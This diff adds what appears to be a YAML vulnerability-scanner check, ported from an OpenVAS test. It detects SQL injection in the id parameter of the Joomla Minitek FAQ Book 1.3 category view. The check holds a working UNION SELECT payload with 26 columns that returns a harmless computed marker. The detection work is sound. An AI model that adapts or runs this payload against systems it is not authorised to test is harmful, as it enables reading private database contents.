@@ -1,0 +1,82 @@
+# Joomla Minitek FAQ Book 1.3 com_faqbook category id SQL injection (no CVE)
+#
+# The id parameter of index.php?option=com_faqbook&view=category is placed in an SQL query without sanitising, so
+# id=-7 UNION SELECT <26 columns> returns the value of the injected expression in the page.
+#
+# Detection (QoD 97): the UNION query of the NVT, with the expression CONCAT_WS(0x3a,0x4e4f43544953,a*b) for two random
+# numbers in the ninth column, must show NOCTIS: followed by the product, a value that is only in the reply if the
+# database computed it.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_joomla_minitek_sql_inj_vuln.nasl (GPL-2.0-only). Improvement over the NVT:
+# the marker is computed by the database and no table (jos_users) is read.
+uid: 524d0930-23c0-4068-981a-a3f73af6774a
+name: "Joomla Minitek FAQ Book com_faqbook category id SQL injection"
+description: |
+  The Minitek FAQ Book component 1.3 for Joomla builds an SQL query from the id parameter of the category view without
+  sanitising it, which lets an attacker read data from the database with a UNION query.
+
+  This check requests index.php?option=com_faqbook&view=category under the web root and /joomla with an id that injects
+  a UNION SELECT of 26 columns whose ninth column is the text NOCTIS: followed by the product of two random numbers.
+  The page shows that product only if the database ran the injected query, which is what the check reports.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [joomla, minitek, faqbook, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS:" + (a * b) }
+    store_as: g
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/joomla"]
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php?option=com_faqbook&view=category&id=-7+union+select+1,2,3,4,5,6,7,8,CONCAT_WS(0x3a,0x4e4f43544953,{{g.a}}*{{g.b}}),10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      #{ ok: inj.status == 200 && stridx(b, g.want) >= 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Joomla Minitek FAQ Book com_faqbook category id SQL injection"
+        description: "A UNION SELECT injected into the id parameter of the com_faqbook category view returned NOCTIS: followed by a product the database computed, so the parameter reaches an SQL query unsanitised."
+        remediation: "Remove or update the Minitek FAQ Book component, or put a filtering layer in front of the com_faqbook category view."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "The injected UNION SELECT in index.php?option=com_faqbook&view=category&id= returned {{g.want}}, a value computed by the database"
+      stop: true
